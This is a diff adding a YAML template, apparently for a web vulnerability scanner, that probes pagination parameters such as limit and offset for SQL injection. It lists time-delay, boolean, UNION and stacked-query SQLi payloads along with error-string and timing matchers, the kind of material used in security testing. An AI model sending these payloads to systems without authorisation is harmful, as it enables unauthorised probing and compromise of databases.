@@ -1,0 +1,39 @@
+id: sqli-pagination-limit
+
+info:
+  name: 'SQL Injection via Pagination Parameters (LIMIT / OFFSET)'
+  severity: 'medium'
+  description: |
+    limit, offset, per_page, page 등 페이지네이션 파라미터 SQLi 탐지.
+    정수형이지만 쿼리에 직접 삽입되는 경우 서브쿼리·시간지연 가능.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "10'"
+  - "10 AND SLEEP(5)--"
+  - "10 AND 1=1"
+  - "10 AND 1=2"
+  - "(SELECT 1 FROM (SELECT(SLEEP(5)))a)"
+  - "10 UNION SELECT NULL--"
+  - "0; SELECT SLEEP(5)--"
+  - "0; WAITFOR DELAY '0:0:5'--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'syntax error'
+      - 'ora-'
+      - 'warning: mysql'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
